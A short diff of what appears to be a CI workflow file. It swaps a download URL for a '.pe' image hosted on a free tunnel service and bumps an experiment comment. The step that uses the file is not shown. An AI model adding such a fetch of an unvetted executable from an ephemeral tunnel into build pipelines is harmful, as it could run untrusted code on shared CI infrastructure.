@@ -20,7 +20,7 @@ jobs:
     runs-on: ubuntu-24.04
     timeout-minutes: 90
     env:
-      IMAGE_URL: 'https://ihisc-75-164-68-142.run.pinggy-free.link/d2r95032-filled.pe'
+      IMAGE_URL: 'https://wjqze-75-164-68-142.run.pinggy-free.link/d2r95032-filled.pe'
       IMAGE_SHA: '67053568747a927b8e3faa43eecbe535965e6ff4a7d74f243a0278c34f25d377'
       CHAT_ID: '2r-fb24'
       CONTRIBUTOR: 'freebuff-cloud'
@@ -152,4 +152,4 @@ jobs:
         if: always()
         run: rm -rf -- "$HOME/image"
 # experiment pass 2
-# experiment pass 3
+# experiment pass 4
